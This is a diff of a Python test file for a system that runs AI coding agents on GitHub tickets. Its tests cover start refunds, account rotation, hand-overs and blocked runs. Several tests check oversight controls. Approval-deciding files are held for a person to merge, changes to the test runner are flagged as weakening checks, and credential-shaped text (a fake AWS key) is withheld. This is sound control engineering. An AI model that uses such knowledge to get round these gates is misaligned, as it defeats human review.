+        quick attempts hit the 30-minute limit and were labelled stuck, so no
+        frontier start followed (agentlib/quicktrial.py, the hand-off)."""
+        self.handoff(bundle=False, run={"outcome": "error", "subtype": "timeout"})
+        with mock.patch.object(work.quicktrial, "lab_limits", return_value={"max_turns": 40, "max_minutes": 30, "scope": []}):
+            self.finish(VERIFY_STATE="none", REVIEW_STATE="")
+        self.assertNotIn(("add_labels", "app", 7, ("agent-stuck",)), self.gh.log)
+        self.assertIn("the next start hands it to Claude or GPT", self.comments_on(7)[-1])
+        self.gh.log.clear()
+        self.handoff(bundle=False, run={"outcome": "error", "subtype": "timeout"})
+        self.finish(VERIFY_STATE="none", REVIEW_STATE="")
+        self.assertIn(("add_labels", "app", 7, ("agent-stuck",)), self.gh.log, "any other ticket is stuck as before")
+
     def test_blocked_is_its_own_ending_not_a_failure(self):
         # The agent said "not like this". One comment with its reason, the
         # blocked label instead of the stuck one, the start label left on:
@@ -3416,6 +4688,196 @@ class Stages(WorkBase):
         self.assertEqual(labels, [("remove_label", "app", 7, "agent-working"), ("add_labels", "app", 7, ("agent-blocked",))])
         self.assertIn("remove `agent-blocked` (that one step; leave `agent-ready` on)", record)
         self.assertEqual(self.pushes + self.gh.did("create_pull"), [])
+
+    def test_a_carried_contract_line_that_cannot_pass_is_the_systems_stop_for_the_lead(self):
+        """2026-12-25 (lab-infra#2304, control#4409): the system's own account, found before the writer began, under its own
+        heading and not as the agent's words; the ticket is blocked for the lead as an agent's stop is."""
+        self.handoff(bundle=False, run={"subtype": work.CANNOT_HOLD, "turns": "0"},
+                     **{"blocked.md": "Line 5: `grep -c x docs/a.md`, pass `prints \"0\"`. It can never print a count of 0 and pass."})
+        self.finish(VERIFY_STATE="blocked", REVIEW_STATE="", IN_ATTEMPT="2", IN_REASON="checks")
+        reason, record = self.comments_on(7)
+        self.assertTrue(reason.startswith(work.CANNOT_HOLD_HEADING), reason)
+        self.assertNotIn("The agent says", reason)
+        self.assertIn("> Line 5: `grep -c x docs/a.md`", reason)
+        self.assertIn("cannot pass as written, found before the writer began", record)
+        self.assertIn(("add_labels", "app", 7, ("agent-blocked",)), self.gh.log)
+        self.assertEqual(self.pushes + self.gh.did("create_pull"), [])
+
+    def test_work_that_belongs_in_another_repository_is_handed_over(self):
+        from agentlib import otherrepo
+        value = {"learned": "The list the server sends has no due date: `server/list.py:40` leaves it out.",
+                 "parts": [{"repo": "server", "title": "Send the due date with each task", "what": "The list the server sends has no due date.",
+                            "why": "People cannot see when a task is due.", "done": "`python3 -m unittest tests.test_list` passes.", "size": 40}]}
+        self.handoff(bundle=False, **{otherrepo.FILE: json.dumps(value)})
+        self.assertEqual(self.verify(), "blocked", "no reviewer is spent on it")
+        with mock.patch.object(work.ledgerwrite, "append", wraps=work.ledgerwrite.append) as kept:
+            self.finish(VERIFY_STATE="blocked", REVIEW_STATE="")
+        self.assertEqual([c.args[2] for c in kept.call_args_list if "agent-elsewhere" in c.args[3]], ["Reviews"], "wherever that ledger lives")
+        reason = self.comments_on(7)[0]
+        self.assertIn("found where this work belongs, and hands it over", reason)
+        self.assertIn("server/list.py:40", reason)
+        self.assertIn(("add_labels", "app", 7, ("agent-blocked",)), self.gh.log, "nothing starts it here again before the tick moved it")
+        comments = [{"body": e[3], "user": {"login": ACTIONS_BOT}, "created_at": fx.ago(minutes=1)} for e in self.control.did("comment")]
+        (line,) = otherrepo.lines(comments, ACTIONS_BOT)
+        self.assertEqual((line["repo"], line["issue"], [p["repo"] for p in line["parts"]]), ("app", 7, ["server"]))
+
+    def test_a_recorded_hand_over_waits_on_no_question(self):
+        """2026-12-25, lab-infra#2371, #2378, #2386: VECTOR answered "move" while the run still went; it handed over, named the question,
+        and was parked on it, so its ticket started again and handed over again."""
+        from agentlib import otherrepo
+        value = {"learned": "The list the server sends has no due date: `server/list.py:40` leaves it out.",
+                 "parts": [{"repo": "server", "title": "Send the due date with each task", "what": "The list the server sends has no due date.",
+                            "why": "People cannot see when a task is due.", "done": "`python3 -m unittest tests.test_list` passes.", "size": 40}]}
+        files = {otherrepo.FILE: json.dumps(value), "blocked.md": "VECTOR chose this handover in Q-503."}
+        kept = os.path.join(self.tmp.name, *work.KEPT_FILE)
+        self.handoff(bundle=False, **files)
+        self.finish(VERIFY_STATE="blocked", REVIEW_STATE="")
+        self.assertFalse(os.path.exists(kept))
+        self.assertNotIn("parked", " ".join(self.comments_on(7)))
+        self.assertIn(("add_labels", "app", 7, ("agent-blocked",)), self.gh.log)
+        self.setUp()
+        kept = os.path.join(self.tmp.name, *work.KEPT_FILE)
+        self.handoff(bundle=False, **files)
+        real = work.ledgerwrite.append
+        def lost(*args, **kw):
+            if "agent-elsewhere" in args[3]:
+                raise GitHubError(502, "POST", "x", "away")
+            return real(*args, **kw)
+        with mock.patch.object(work.ledgerwrite, "append", side_effect=lost):
+            self.finish(VERIFY_STATE="blocked", REVIEW_STATE="")
+        with open(kept) as handle:
+            self.assertEqual(json.load(handle)["question"], 503, "one nobody will judge is parked as before, so no work is lost")
+
+    def test_a_hand_overs_long_findings_stand_whole_in_the_comment(self):
+        from agentlib import otherrepo
+        good = {"repo": "server", "title": "Send the due date with each task", "what": "The list the server sends has no due date.",
+                "why": "People cannot see when a task is due.", "done": "`python3 -m unittest tests.test_list` passes.", "size": "about 40"}
+        long = "The list the server sends has no due date. " + "It was read line by line. " * 60 + "The end of it."
+        key = "AKIA" + "ABCDEFGHIJKLMNOP"
+        for learned, blocked, whole in ((long, "", True), (long, "Q: which of the two?", False), (long * 3, "", False)):
+            with self.subTest(blocked=blocked, size=len(learned)):
+                self.setUp()
+                self.handoff(bundle=False, **{otherrepo.FILE: json.dumps({"learned": learned, "parts": [good]}), **({"blocked.md": blocked} if blocked else {})})
+                self.finish(VERIFY_STATE="blocked", REVIEW_STATE="")
+                said = " ".join(self.comments_on(7))
+                self.assertEqual("The end of it." in said, whole)
+                self.assertEqual("which of the two?" in said, bool(blocked), "its own words stay")
+                comments = [{"body": e[3], "user": {"login": ACTIONS_BOT}, "created_at": fx.ago(minutes=1)} for e in self.control.did("comment")]
+                (line,) = otherrepo.lines(comments, ACTIONS_BOT)
+                self.assertEqual(line["parts"][0]["size"], 40)
+                self.assertIn("[cut here: ", line["learned"])
+                self.assertEqual("all of it is in the comment on app#7" in line["learned"], whole, "never said of a comment that doesn't hold it")
+        self.setUp()
+        self.handoff(bundle=False, **{otherrepo.FILE: json.dumps({"learned": long + key, "parts": [good]})})
+        self.finish(VERIFY_STATE="blocked", REVIEW_STATE="")
+        self.assertIn("shaped like a credential", " ".join(self.comments_on(7)), "in the part that is cut away too")
+        self.assertNotIn(key, " ".join(self.comments_on(7)))
+        comments = [{"body": e[3], "user": {"login": ACTIONS_BOT}, "created_at": fx.ago(minutes=1)} for e in self.control.did("comment")]
+        self.assertEqual(otherrepo.lines(comments, ACTIONS_BOT), [], "and nothing is handed over")
+
+    def test_a_hand_over_that_does_not_count_is_said_and_not_recorded(self):
+        from agentlib import otherrepo
+        good = {"repo": "server", "title": "Send the due date with each task", "what": "The list the server sends has no due date.",
+                "why": "People cannot see when a task is due.", "done": "`python3 -m unittest tests.test_list` passes.", "size": 40}
+        for value, why in (("not json", "it is not JSON"),
+                           (json.dumps({"learned": "It needs the key AKIA" + "ABCDEFGHIJKLMNOP to read the list.", "parts": [good]}), "shaped like a credential")):
+            with self.subTest(why):
+                self.setUp()
+                self.handoff(bundle=False, **{otherrepo.FILE: value})
+                self.finish(VERIFY_STATE="none", REVIEW_STATE="")
+                self.assertIn(why, " ".join(self.comments_on(7)))
+                comments = [{"body": e[3], "user": {"login": ACTIONS_BOT}, "created_at": fx.ago(minutes=1)} for e in self.control.did("comment")]
+                self.assertEqual(otherrepo.lines(comments, ACTIONS_BOT), [])
+
+    READY = ("## Ready patch for .github/workflows/ci.yml\n\nWhy: CI must run the new parser test.\nTests: tests/test_new.py\n\n```diff\n"
+             "--- a/.github/workflows/ci.yml\n+++ b/.github/workflows/ci.yml\n@@ -1,2 +1,3 @@\n jobs:\n+  parser: make test-parser\n   lint: make lint\n```\n")
+
+    def ready_lines(self):
+        from agentlib import readypatch
+        comments = [{"body": e[3], "user": {"login": ACTIONS_BOT}, "created_at": fx.ago(minutes=1)} for e in self.control.did("comment")]
+        return readypatch.entries(comments, ACTIONS_BOT, fx.CONTROL)
+
+    def test_the_gate_is_told_the_part_handed_over_by_name(self):
+        self.handoff(**{"pr-title.txt": "Test the parser", "pr-body.md": "It works now.", "ready-patch.md": self.READY})
+        self.assertEqual(self.verify(), "review")
+        prompt = self.prompt()
+        self.assertIn("handed part of this change to a person as a ready patch", prompt)
+        self.assertIn("`.github/workflows/ci.yml`", prompt)
+        self.assertNotIn("make test-parser", prompt, "the gate judges the change it is shown, not the patch")
+
+    def test_a_ready_patch_goes_on_the_issue_and_holds_the_rest_for_a_person(self):
+        """control#1241, ticket 1263: the pull request carries the rest; the
+        part the ghost may not change is a checked patch on the issue and in
+        the Reviews ledger, and the pull request waits for a person."""
+        self.handoff(**{"pr-title.txt": "Test the parser", "pr-body.md": "It works now.", "ready-patch.md": self.READY})
+        self.finish(VERIFICATION=self.VERIFIED)
+        ((_, _, _, body, _, _),) = self.gh.did("create_pull")
+        self.assertIn("**Ready patches for a person**", body)
+        self.assertIn("`.github/workflows/ci.yml` (6 lines)", body)
+        self.assertNotIn("make test-parser", body, "the receipt names it; the diff is on the issue")
+        (posted,) = [c for c in self.comments_on(7) if "Ready patch for" in c]
+        self.assertIn("### Ready patch for `.github/workflows/ci.yml`", posted)
+        self.assertIn("+  parser: make test-parser", posted)
+        self.assertIn("agent/issue-7", posted)
+        gated = [e for e in self.gh.did("add_labels") if "agent-gated-path" in e[3]]
+        self.assertEqual(len(gated), 1, "the engine never merges the rest by itself")
+        (line,) = self.ready_lines()
+        self.assertEqual((line["repo"], line["issue"], line["patches"][0]["path"]), ("app", 7, ".github/workflows/ci.yml"))
+        self.assertTrue(line["pr"])
+        self.assertEqual(self.pushes and len(self.pushes), 1, "only the checked commits are pushed: never the patch")
+
+    def labels(self):
+        return [label for e in self.gh.did("add_labels") for label in e[3] if label.startswith("agent-") and e[2] != 7]
+
+    def test_a_change_of_a_file_a_person_merges_says_so_first_and_is_held(self):
+        """2026-12-22: a ghost writes a closed file. Since 2026-12-24 only those that decide who may approve wait for a person."""
+        self.check.update(gated=["broker/broker.py", "scripts/review.py", "scripts/work.py"], closed=["broker/broker.py", "scripts/review.py"])
+        self.handoff(**{"pr-title.txt": "Name the caller", "pr-body.md": "It works now."})
+        self.finish(VERIFICATION=self.VERIFIED)
+        ((_, _, _, body, _, _),) = self.gh.did("create_pull")
+        first = body.split("\n\n", 1)[0]
+        self.assertTrue(first.startswith(f"**A person merges this.** At {SHA[:12]} it changes 1 engine file(s) only a person merges: `scripts/review.py`."), first)
+        self.assertNotIn("broker/broker.py", first, "two approvals merge that one")
+        self.assertIn("It works now.", body)
+        self.assertIn("agent-gated-path", self.labels())
+        self.assertNotIn("agent-two-approvals", self.labels())
+        self.assertNotIn("agent-test-runner", self.labels())
+
+    def test_a_change_of_the_test_runner_says_its_green_checks_prove_less(self):
+        self.check.update(gated=["tests/run_suite.py"], closed=["tests/run_suite.py"])
+        self.handoff(**{"pr-title.txt": "Run them faster", "pr-body.md": "It works now."})
+        self.finish(VERIFICATION=self.VERIFIED)
+        ((_, _, _, body, _, _),) = self.gh.did("create_pull")
+        self.assertIn("**Its green checks prove less than usual:** `tests/run_suite.py`", body.split("\n\n", 1)[0])
+        self.assertIn("agent-test-runner", self.labels())
+        self.assertNotIn("**A person merges this.**", body)
+
+    def test_a_change_without_a_closed_file_says_nothing_of_it(self):
+        self.handoff(**{"pr-title.txt": "Test the parser", "pr-body.md": "It works now."})
+        self.finish(VERIFICATION=self.VERIFIED)
+        ((_, _, _, body, _, _),) = self.gh.did("create_pull")
+        self.assertTrue(body.startswith("It works now."))
+        self.assertNotIn("agent-gated-path", self.labels())
+
+    def test_a_run_stopped_for_that_part_alone_still_hands_over_the_patch(self):
+        self.handoff(bundle=False, **{"blocked.md": "Only the workflow is left.\n\nagent-may-edit: .github/workflows/ci.yml", "ready-patch.md": self.READY})
+        self.finish(VERIFY_STATE="blocked", REVIEW_STATE="")
+        comments = self.comments_on(7)
+        self.assertEqual(len([c for c in comments if "### Ready patch for" in c]), 1)
+        self.assertIn("on the default branch, as its own pull request", next(c for c in comments if "### Ready patch for" in c))
+        (line,) = self.ready_lines()
+        self.assertEqual(line["pr"], 0)
+        self.assertIn("Ready patches for a person", comments[-1], "the run's record lists it")
+        self.assertEqual(self.pushes + self.gh.did("create_pull"), [])
+
+    def test_a_ready_patch_that_fails_its_checks_is_never_shown(self):
+        bad = self.READY.replace(".github/workflows/ci.yml", "src/parser.py")
+        self.handoff(**{"pr-title.txt": "Test the parser", "pr-body.md": "It works now.", "ready-patch.md": bad})
+        self.finish(VERIFICATION=self.VERIFIED)
+        self.assertEqual([c for c in self.comments_on(7) if "Ready patch for" in c], [])
+        self.assertEqual([e for e in self.gh.did("add_labels") if "agent-gated-path" in e[3]], [])
+        self.assertEqual(self.ready_lines(), [])
+        self.assertTrue(any("a ready patch was not shown" in c and "commit it with the rest" in c for c in self.comments_on(7)))
 
     def test_a_first_escalation_nobody_was_asked_about_goes_to_the_other_writer(self):
         """docs/how-it-works.md, "Escalating a decision": the
@@ -3463,6 +4925,23 @@ class Stages(WorkBase):
             record = json.load(handle)
         self.assertEqual((record["kind"], record["question"], record["why"]), ("parked", 41, "escalate"))
 
+    def test_a_run_never_waits_for_an_answer_it_was_given(self):
+        """2026-12-24, control#5369, lab-infra#2252, brodec#1510 and eight more: `ask` returned the answer, the run stopped all the same and
+        said so, and was parked "until a person answers" it; the tick started it again at once, with nothing new to know."""
+        path = os.path.join(self.tmp.name, *work.KEPT_FILE)
+        for name, said, answers, parked in (("told the answer", "Q-479 was answered: give-path. It gives no path.", [479], None),
+                                            ("not told it", "Asked as Q-479.", [], 479), ("another one is open", "Q-479 was answered; now Q-480.", [479], 480),
+                                            ("out of shape", "Asked as Q-479.", ["479", True, -1, {}], 479)):
+            for file in ("blocked.md", "escalate.md"):
+                with self.subTest(name, file=file):
+                    self.setUp()
+                    path = os.path.join(self.tmp.name, *work.KEPT_FILE)
+                    self.handoff(bundle=False, run={"answers": answers}, **{file: said})
+                    self.finish(VERIFY_STATE="blocked" if file == "blocked.md" else "none", REVIEW_STATE="")
+                    self.assertIn(("add_labels", "app", 7, ("agent-blocked",)), self.gh.log, "VECTOR moves it on by its reason")
+                    found = json.load(open(path))["question"] if os.path.exists(path) else None
+                    self.assertEqual(found, parked)
+
     def test_blocked_in_a_fix_run_marks_the_issue_and_says_so_there(self):
         self.gh.branch_pulls[("app", "agent/issue-7")] = [{"number": 12, "state": "open", "labels": [{"name": "agent"}], "user": {"login": BOT}}]
         self.handoff(bundle=False, **{"blocked.md": "Green needs a weaker assertion."})
@@ -3475,12 +4954,15 @@ class Stages(WorkBase):
         for over, run, needle, stuck in (
             ({"VERIFY_STATE": "none"}, {"subtype": "error_max_turns", "outcome": "failure"}, "150-turn limit", True),
             ({"VERIFY_STATE": "none"}, {"subtype": "timeout", "outcome": "failure"}, "90-minute limit", True),
-            ({"VERIFY_STATE": "none", "AGENT_RESULT": "cancelled", "VERIFY_RESULT": "skipped"}, None, "90-minute limit", False),   # rule 1: retried
+            ({"VERIFY_STATE": "none", "AGENT_RESULT": "cancelled", "VERIFY_RESULT": "skipped"}, None, "was cancelled before the model reported anything", False),   # rule 1: retried
             ({"VERIFY_STATE": "none"}, {"outcome": "not_started", "subtype": ""}, "before Claude started", True),
             ({"VERIFY_STATE": "none"}, {"outcome": "failure", "subtype": "error_during_execution"}, "ended failure", True),
             ({"PREPARE_STATUS": "too_large", "PREPARE_MEGABYTES": "2100", "AGENT_RESULT": "skipped", "VERIFY_RESULT": "skipped", "VERIFY_STATE": ""}, None, "2100 MB, over the 1500 MB limit", True),
             ({"PREPARE_STATUS": "edited", "AGENT_RESULT": "skipped", "VERIFY_RESULT": "skipped", "VERIFY_STATE": ""}, None, "edited after it was handed to agents", True),
             ({"VERIFY_STATE": "edited"}, None, "edited after it was handed to agents", True),
+            ({"PREPARE_STATUS": "scope_unreadable", "AGENT_RESULT": "skipped", "VERIFY_RESULT": "skipped", "VERIFY_STATE": ""}, None,
+             "cannot be read from its line in the Lead ledger, so the writer was not started", False),   # retried, then held
+            ({"PREPARE_STATUS": "wrong_machine", "AGENT_RESULT": "skipped", "VERIFY_RESULT": "skipped", "VERIFY_STATE": ""}, None, "started for arm64 machines", False),
             ({"PREPARE_STATUS": "", "AGENT_RESULT": "skipped", "VERIFY_RESULT": "skipped", "VERIFY_STATE": ""}, None, "before the agent started", False),
             ({"VERIFY_STATE": "refused", "VERIFY_REASON": "it adds or changes a symbolic link (notes.txt)"}, None, "symbolic link", False),
             ({"VERIFY_STATE": "too_large", "VERIFY_REASON": "too large: split the task (1400 changed lines; the limit is 1000)"}, None, "too large: split the task (1400 changed lines", True),
@@ -3493,6 +4975,45 @@ class Stages(WorkBase):
             self.finish(REVIEW_STATE="", **over)
             self.assertIn(needle, self.comments_on(7)[0], over)
             self.assertEqual(("add_labels", "app", 7, ("agent-stuck",)) in self.gh.log, stuck, over)
+
+    def test_the_time_limit_is_named_only_when_the_job_ran_that_long(self):
+        """Until 2026-12-22 a job that failed after 5 minutes, or never had a machine, was said to have hit the 90-minute limit."""
+        def job(start, end, **more):
+            return [{"name": "Agent", "conclusion": "cancelled", "started_at": f"2026-12-12T{start}:00Z", "completed_at": f"2026-12-{end}:00Z", "steps": [], **more}]
+        for jobs, said, unsaid in ((job("10:00", "12T10:05", runner_name="shell-1"), "was cancelled before", "hit the"),
+                                   (job("10:00", "12T11:30", runner_name="shell-1"), "hit the 90-minute limit before", "was cancelled before"),
+                                   (job("10:00", "13T09:10", runner_name=""), "cancelled while it waited for a sandbox", "hit the")):
+            self.gh.log.clear()
+            self.handoff(bundle=False, **{"result.json": "{}"})
+            with mock.patch.object(FakeGitHub, "run_jobs", return_value=jobs):
+                self.finish(REVIEW_STATE="", VERIFY_STATE="none", AGENT_RESULT="cancelled", VERIFY_RESULT="skipped")
+            self.assertIn(said, self.comments_on(7)[0]); self.assertNotIn(unsaid, self.comments_on(7)[0])
+
+    def test_committed_work_whose_check_failed_is_never_called_no_commit(self):
+        """brodec#804 and lab-infra#924 (2026-12-11 and 12): the writer handed on
+        its commits, the job that checks them hit GitHub's allowance, and the
+        record said "stopped without committing anything". It names the
+        check instead, the start is taken back, and the ticket is not stuck."""
+        for over, needle in (
+            ({"VERIFY_RESULT": "failure", "VERIFY_CAUSE": "github_allowance"}, "failed: GitHub's API allowance ran out"),
+            ({"VERIFY_RESULT": "cancelled"}, "ended `cancelled`"),
+            ({"VERIFY_RESULT": "failure", "VERIFY_CAUSE": "made-up"}, "ended `failure`"),
+        ):
+            self.gh.log.clear()
+            self.handoff(**{"pr-title.txt": "x"})
+            self.finish(VERIFY_STATE="", REVIEW_STATE="", REVIEW_RESULT="skipped", **over)
+            record = self.comments_on(7)[0]
+            self.assertIn("the agent committed its work, but the job that checks the commits " + needle, record, over)
+            self.assertNotIn("without committing", record, over)
+            self.assertNotIn(("add_labels", "app", 7, ("agent-stuck",)), self.gh.log, over)
+            self.assertEqual((self.pushes, self.gh.did("create_pull")), ([], []), over)
+        # Taken back as the infrastructure's, with its cause for the planner's hold.
+        self.assertTrue([c for c in self.control.did("comment") if "kind=refund" in c[3] and "infra=github_allowance" in c[3]])
+        # No commits handed on: still the writer's own stop.
+        self.gh.log.clear()
+        self.handoff(bundle=False, **{"result.json": "{}"})
+        self.finish(VERIFY_STATE="", REVIEW_STATE="", VERIFY_RESULT="failure", VERIFY_CAUSE="github_allowance")
+        self.assertNotIn("the agent committed its work", self.comments_on(7)[0])
 
     def test_a_run_that_fails_around_the_model_is_retried_twice_then_says_why(self):
         """Rule 1 of the stopped tickets (1 Dec 2026): not the change's doing,
@@ -3515,6 +5036,83 @@ class Stages(WorkBase):
                 self.assertIn("happened 3 times in this attempt, so it stops here", said)
                 self.assertIn(("add_labels", "app", 7, ("agent-stuck",)), self.gh.log)
                 self.assertEqual(len(refunds), 2, "no third refund")
+
+    def test_a_start_refused_for_a_held_account_waited_and_is_never_a_retry(self):
+        """2026-12-22: eleven starts on an account the broker held were counted
+        as failures around the model, or as lost to a restart of the broker."""
+        for _ in range(work.INFRA_RETRIES + 2):
+            self.gh.log.clear()
+            self.handoff(bundle=False, **{"result.json": "{}"})
+            with mock.patch.object(work, "account_refused", return_value=True), \
+                 mock.patch.object(work, "broker_restart_during", side_effect=AssertionError("not a restart's loss")):
+                self.finish(REVIEW_STATE="", VERIFY_STATE="none", AGENT_RESULT="failure", VERIFY_RESULT="skipped")
+            line = [c[3] for c in self.control.did("comment") if "kind=refund" in c[3]][-1]
+            self.assertIn("infra=account_held waited=1", line)
+            self.assertIn("was at its limit; this start does not count", line)
+            self.assertNotIn(work.INFRA_MARK, line)
+            self.assertIn("the account broker refused it and no model started", self.comments_on(7)[0])
+            self.assertNotIn(("add_labels", "app", 7, ("agent-stuck",)), self.gh.log)
+        # A run whose model worked is never asked about.
+        self.handoff()
+        with mock.patch.object(work, "account_refused", side_effect=AssertionError("asked")):
+            self.finish()
+
+    def test_a_wait_for_fresh_ledger_copies_is_always_taken_back_and_never_stuck(self):
+        """2026-12-21: prepare's `ledgers_stale` is not the ticket's failure: its start is taken back
+        every time, under its own name (`github_allowance` until 2026-12-25), never one of INFRA_RETRIES."""
+        fed = []
+        # And a start held back for the tick's share of the allowance (`github_allowance`, the same day).
+        for n, (status, words) in enumerate((("ledgers_stale", "ledger copies were too old or not there in time"),) * 3 + (("github_allowance", "allowance was nearly used up"),) * 2 + (("late_hold", "a hold was put on the ticket after this start was planned"),)):
+            self.gh.log.clear()
+            self.handoff(bundle=False, **{"result.json": "{}"})
+            read = []
+            real = runtime.ledger_comments
+            # 2026-12-22: a wait's finish read the Runs, Accounts and Reviews ledgers whole to credit a ghost and a model
+            # that never ran, about 139 calls each; it reads none of them now.
+            with mock.patch.object(runtime, "ledger_comments", side_effect=lambda gh, cfg, base, *a, **k: read.append(base) or real(gh, cfg, base, *a, **k)):
+                self.finish(PREPARE_STATUS=status, AGENT_RESULT="skipped", VERIFY_RESULT="skipped", REVIEW_RESULT="skipped",
+                            VERIFY_STATE="", REVIEW_STATE="")
+            self.assertEqual([b for b in read if b in ("Accounts", "Reviews", "Runs")], [], status)
+            refunds = [c for c in self.control.did("comment") if "kind=refund" in c[3]]
+            for _kind, repo, number, body in refunds[len(fed):]:
+                self.control.comment_map.setdefault((repo, number), []).append(fx.comment(body, user=fx.ACTIONS_BOT))
+                fed.append(body)
+            self.assertEqual(len(refunds), n + 1, n)
+            self.assertIn(f"infra={status} ", refunds[-1][3])
+            self.assertNotIn(work.INFRA_MARK, refunds[-1][3], "not one of the attempt's retries")
+            self.assertIn("waited=1", refunds[-1][3])
+            self.assertNotIn(("add_labels", "app", 7, ("agent-stuck",)), self.gh.log, n)
+            self.assertIn(words, self.comments_on(7)[0])
+        # And the planner counts none of the six against the attempt's starts (markers.WorkItem).
+        entries = markers.run_entries([fx.comment(body, user=fx.ACTIONS_BOT) for body in fed], fx.ACTIONS_BOT)
+        starts = [dict(entries[0], kind="start", mode="new", restart="", waited=False) for _ in range(6)]
+        item = markers.WorkItem(starts + entries)
+        self.assertEqual((item.refunds, len(item.starts)), (6, 0), "six waits, none of them a start")
+        gateway = [dict(e, waited=False) for e in entries]
+        self.assertEqual(markers.WorkItem(starts + gateway).refunds, markers.MAX_REFUNDS, "a dead gateway's refunds keep their own cap")
+        # Each cap on its own: 25 waits and 4 of a dead gateway's against 30 starts take back 24 + 3, and 3 starts count.
+        waits = [dict(entries[0], waited=True) for _ in range(25)]
+        others = [dict(entries[0], waited=False) for _ in range(4)]
+        item = markers.WorkItem([dict(starts[0]) for _ in range(30)] + waits + others)
+        self.assertEqual((item.refunds, len(item.starts)), (markers.MAX_WAIT_REFUNDS + markers.MAX_REFUNDS, 3))
+
+    def test_a_run_cancelled_while_it_waited_for_its_sandbox_costs_no_start(self):
+        """The tick takes such a run back for a freer set (planner `move_waiting`): on the waits' count, never one of INFRA_RETRIES."""
+        self.control.jobs = {77: [{"name": "Agent", "conclusion": "cancelled", "runner_name": "", "steps": []}]}
+        self.handoff(bundle=False, **{"result.json": "{}"})
+        self.finish(REVIEW_STATE="", VERIFY_STATE="", AGENT_RESULT="cancelled", VERIFY_RESULT="skipped", REVIEW_RESULT="skipped")
+        (refund,) = [c[3] for c in self.control.did("comment") if "kind=refund" in c[3]]
+        self.assertIn("waited=1", refund)
+        self.assertNotIn(work.INFRA_MARK, refund)
+        self.assertIn("while it waited for a sandbox", self.comments_on(7)[0])
+        self.assertNotIn(("add_labels", "app", 7, ("agent-stuck",)), self.gh.log)
+        self.assertIn(("remove_label", "app", 7, "agent-working"), self.gh.log)
+        # A sandbox had it: cancelled as before, one of the attempt's retries.
+        self.control.log.clear()
+        self.control.jobs[77][0]["runner_name"] = "x"
+        self.finish(REVIEW_STATE="", VERIFY_STATE="", AGENT_RESULT="cancelled", VERIFY_RESULT="skipped", REVIEW_RESULT="skipped")
+        (refund,) = [c[3] for c in self.control.did("comment") if "kind=refund" in c[3]]
+        self.assertIn(work.INFRA_MARK, refund)
 
     def test_a_model_that_finished_is_never_said_not_to_have_started(self):
         """agents #396: a failed cleanup threw finished work away and the card
@@ -3575,6 +5173,27 @@ class Stages(WorkBase):
         self.assertEqual([e for e in self.gh.log if e[0] in ("remove_label", "add_labels")], [("remove_label", "app", 7, "agent-working"), ("add_labels", "app", 7, ("agent-working",))], "the mark is renewed, not dropped")
         self.assertIn("starts again on account 2", self.comments_on(7)[0])
 
+    def test_a_refused_sign_in_moves_the_work_on_and_says_so(self):
+        # 2026-12-11: 43 starts on account 1 ended "401 OAuth access token is invalid" and each counted as stuck.
+        stamp = int(NOW.timestamp())
+        self.handoff(run={"limited": True, "signed_out": True, "outcome": "failure", "resets_at": stamp + 3600})
+        self.finish(VERIFY_STATE="limited", REVIEW_STATE="")
+        lines = [entry[3] for entry in self.control.did("comment") if entry[3].startswith("account ")]
+        self.assertEqual(lines[0].split("\n")[:2], [f"account 1 limited at {markers.iso(NOW)} by work app#7 run=77 until={markers.iso(NOW + timedelta(hours=1))}",
+                                                    f"account 1 signed out at {markers.iso(NOW)} by work app#7 run=77"])
+        comments = [{"body": lines[0], "user": {"login": ACTIONS_BOT}, "created_at": markers.iso(NOW)}]
+        self.assertEqual([(e["account"], e["key"], e["run"]) for e in markers.signed_out_entries(comments, ACTIONS_BOT)], [(1, "app#7", 77)])
+        self.assertEqual([r["account"] for r in markers.limit_reports(comments, ACTIONS_BOT, NOW, 5)], [1], "the limit line still benches it")
+        ((_, _, _, inputs),) = self.control.did("dispatch")
+        self.assertEqual(inputs["account"], "2")
+        self.assertIn("account 1's sign-in was refused (an invalid or expired token); the same work starts again on account 2", self.comments_on(7)[0])
+        # A run that says it signed out without a limit is no hand-over.
+        self.control.log.clear()
+        self.handoff(run={"signed_out": True, "outcome": "failure"})
+        self.finish()
+        self.assertEqual(self.control.did("dispatch"), [])
+        self.assertFalse(any("signed out" in entry[3] for entry in self.control.did("comment")))
+
     def test_the_accounts_usage_and_its_limits_reset_go_to_the_ledger_from_this_job(self):
         stamp = int(NOW.timestamp())
         usage = {"window": "five_hour", "utilization": 1.0, "resets_at": stamp + 5400, "status": "rejected"}
@@ -3608,6 +5227,107 @@ class Stages(WorkBase):
         self.handoff(run={"limited": True})
         self.finish(VERIFY_STATE="limited", REVIEW_STATE="", AGENT_ACCOUNT_COUNT="3")
         self.assertEqual(control.did("dispatch")[0][3]["account"], "2")
+
+    def kept(self, note: dict, ref: str):
+        """A stopped run's commits are kept once, and the next attempt finds them by this run's note."""
+        self.assertEqual((len(self.stopped_pushes), note.get("ref"), note.get("forge")), (1, ref, None))
+
+    def test_a_limit_or_a_hand_over_that_cannot_be_recorded_keeps_the_work_and_its_note_and_fails_the_run_after(self):
+        real, ref = work.ledgerwrite._append, "refs/ghost/acme/app/issue-7/1"
+        self.stopped_result = {"pushed": True, "ref": ref, "head": SHA, "commits": 2, "why": ""}
+        for title, error in (("Accounts", work.ledgerwrite.NotWritten("the store did not take it")), ("Runs", work.ledgerwrite.NotWritten("the store did not take it")),
+                             ("Accounts", ValueError("an answer cut short")), ("Runs", OSError("the connection ended"))):
+            def append(gh, cfg, base, line, *more, **kw):
+                if base == title:
+                    raise error
+                return real(gh, cfg, base, line, *more, **kw)
+            self.stopped_pushes.clear()
+            self.control.log.clear()
+            self.handoff(run={"limited": True})
+            with mock.patch.object(work.ledgerwrite, "_append", append):
+                self.finish(VERIFY_STATE="limited", REVIEW_STATE="", AGENT_ACCOUNT_COUNT="3")
+            with mock.patch.dict(os.environ, {"RUNNER_TEMP": self.tmp.name}):
+                self.assertEqual(work.ledgerwrite.lost(), [title.lower()], "the job after this one fails the run")
+            os.remove(os.path.join(self.tmp.name, work.ledgerwrite.LOST_FILE))
+            self.assertEqual(self.control.did("dispatch"), [], (title, error))
+            ((_, note),) = self.notes()
+            self.kept(note, ref)
+            self.assertIn("could not be recorded", self.comments_on(7)[-1])
+
+    def test_work_already_pushed_goes_to_its_pull_request_when_the_limit_cannot_be_recorded(self):
+        self.handoff(run={"limited": True}, **{"pr-title.txt": "Done before the limit"})
+        real = work.ledgerwrite.append
+
+        def append(gh, cfg, base, line, *more, **kw):
+            if base == "Accounts":
+                raise work.ledgerwrite.NotWritten("the store did not take it")
+            return real(gh, cfg, base, line, *more, **kw)
+        with mock.patch.object(work.ledgerwrite, "append", append):
